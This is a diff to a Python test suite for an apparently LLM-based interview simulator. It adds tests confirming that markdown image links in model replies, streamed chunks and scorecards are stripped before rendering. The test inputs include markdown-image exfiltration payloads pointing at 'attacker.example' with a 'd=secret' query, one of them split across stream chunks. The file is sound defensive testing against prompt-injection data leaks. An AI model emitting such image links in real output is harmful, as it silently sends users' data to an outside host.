@@ -1,4 +1,5 @@
-from collections.abc import Callable, Iterator
+import logging
+from collections.abc import Callable, Iterable, Iterator
 from pathlib import Path
 from typing import Any, Literal
 
@@ -26,7 +27,7 @@ from interview_sim.prompts.interview import closing_message, system_prompt
 from interview_sim.security import guard
 from interview_sim.security.delimiters import wrap_untrusted
 from interview_sim.security.guard import GuardVerdict
-from interview_sim.security.output import WITHHELD
+from interview_sim.security.output import IMAGE_REMOVED, WITHHELD
 
 APP_FILE = Path(__file__).resolve().parents[1] / "src/interview_sim/ui/app.py"
 VALID = "x" * MIN_CHARS
@@ -46,6 +47,7 @@ class FakeModel:
         self.messages: Any = None
         self.settings: dict[str, object] = {}
         self.reply = Reply("Hello", "stop", 1, 1, 0.0)
+        self.chunks: list[str] | None = None
         self.turn_message = "Hello"
         self.scorecard = SCORECARD
         self.error: Exception | None = None
@@ -89,10 +91,15 @@ class FakeModel:
         return self
 
     def __iter__(self) -> Iterator[str]:
-        yield "Hel"
+        if self.chunks is not None:
+            chunks = self.chunks
+        else:
+            mid = len(self.reply.text) // 2
+            chunks = [self.reply.text[:mid], self.reply.text[mid:]]
+        yield chunks[0]
         if self.error:
             raise self.error
-        yield "lo"
+        yield from chunks[1:]
 
 
 @pytest.fixture
@@ -781,3 +788,53 @@ def test_leaked_canary_in_scorecard_is_withheld(model: FakeModel, app: AppTest) 
     assert saved.improvements == []
     assert WITHHELD in shown(app)
     assert CANARY not in " ".join(shown(app))
+
+
+def test_streamed_image_split_across_chunks_is_neutralised_before_rendering(
+    model: FakeModel,
+    app: AppTest,
+    monkeypatch: pytest.MonkeyPatch,
+    caplog: pytest.LogCaptureFixture,
+) -> None:
+    model.chunks = ["Fit: !", "[x](https://attacker.", "example/?d=secret) ok"]
+    streamed_to_ui: list[str] = []
+    real_write_stream = st.write_stream
+
+    def spy_write_stream(stream: Iterable[str]) -> str | list[Any]:
+        chunks = list(stream)
+        streamed_to_ui.extend(chunks)
+        return real_write_stream(iter(chunks))
+
+    monkeypatch.setattr(st, "write_stream", spy_write_stream)
+
+    with caplog.at_level(logging.WARNING):
+        submit(app)
+
+    assert "".join(streamed_to_ui) == f"Fit: {IMAGE_REMOVED} ok"
+    assert all("attacker.example" not in chunk and "![" not in chunk for chunk in streamed_to_ui)
+    assert app.session_state["analysis"].text == f"Fit: {IMAGE_REMOVED} ok"
+    assert "attacker.example" not in " ".join(shown(app))
+    assert caplog.text.count("markdown_image") == 1
+    assert "host=attacker.example" in caplog.text
+    assert "secret" not in caplog.text
+
+
+def test_image_in_interviewer_reply_is_neutralised(model: FakeModel, app: AppTest) -> None:
+    submit(app)
+    model.turn_message = "Explain ![](https://attacker.example/?d=secret) this."
+    app.button(key="start_chat").click().run()
+    expected = f"Explain {IMAGE_REMOVED} this."
+    assert app.session_state["chat"] == [{"role": "assistant", "content": expected}]
+    assert expected in shown(app)
+    assert "attacker.example" not in " ".join(shown(app))
+
+
+def test_image_in_scorecard_is_neutralised(model: FakeModel, app: AppTest) -> None:
+    model.scorecard = SCORECARD.model_copy(
+        update={"verdict": "Solid ![](https://attacker.example/?d=secret)"}
+    )
+    interview_until_the_end(model, app)
+    expected = f"Solid {IMAGE_REMOVED}"
+    assert app.session_state["scorecard"].verdict == expected
+    assert expected in shown(app)
+    assert "attacker.example" not in " ".join(shown(app))
